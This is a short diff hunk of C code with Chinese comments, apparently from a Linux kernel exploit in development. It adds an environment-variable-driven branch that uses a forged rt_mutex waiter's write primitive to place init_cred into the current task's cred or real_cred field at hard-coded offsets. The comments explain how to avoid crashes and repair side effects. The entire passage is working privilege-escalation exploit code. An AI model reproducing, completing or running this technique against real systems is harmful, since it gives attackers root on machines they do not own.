@@ -2773,7 +2773,16 @@ static void stamp_waiter(void)
                 ? (uint64_t)strtoull(getenv("G12_SENTINEL"), NULL, 0)   /* ★A582: 唯一哨兵，自证落地 */
                 : 0;      /* waiter.rb_right = 0（内核只读用户缓冲，不回写 family） */
             *(uint64_t *)(buf + 0x90) = _tgt;   /* waiter.rb_left = 写目标 */
-            if (getenv("G12_PIW_EMPTY")) {   /* ★A609: leaf-zero 写 0 到 task->pi_waiters.rb_node(0x8E0)
+            if (getenv("G12_CREDHACK")) {   /* ★A610: 按公开实现的做法：把 init_cred 直接写进 task->cred
+                                              * （不再伪造 cred）。副作用会写 [init_cred+8]（他们的实现里是
+                                              * init_cred.gid/suid，事后用 leaf-zero 修）；我们这里先验证
+                                              * 该页是否可写、以及写完能否走到用户态。 */
+                *(uint64_t *)(buf + 0x80) = (uint64_t)strtoull(getenv("G12_CREDHACK"), NULL, 0);
+                *(uint64_t *)(buf + 0x90) = (uint64_t)g_task + (getenv("G12_CRED_REAL") ? 0x7f0ULL : 0x7f8ULL);
+                { char _cb8[144]; snprintf(_cb8, sizeof _cb8, "credhack val=%s tgt=%llx slot=%s",
+                    getenv("G12_CREDHACK"), (unsigned long long)((uint64_t)g_task + (getenv("G12_CRED_REAL") ? 0x7f0ULL : 0x7f8ULL)),
+                    getenv("G12_CRED_REAL") ? "real_cred" : "cred"); mark(_cb8); }
+            } else if (getenv("G12_PIW_EMPTY")) {   /* ★A609: leaf-zero 写 0 到 task->pi_waiters.rb_node(0x8E0)
                                               * ⇒ chain+0x5dc 的 insert 走空树分支（会显式清零 node->pc，
                                               *   不触发 rb_insert_color_cached+0x44 的 [0+8] 崩溃）。 */
                 *(uint64_t *)(buf + 0x80) = 0;
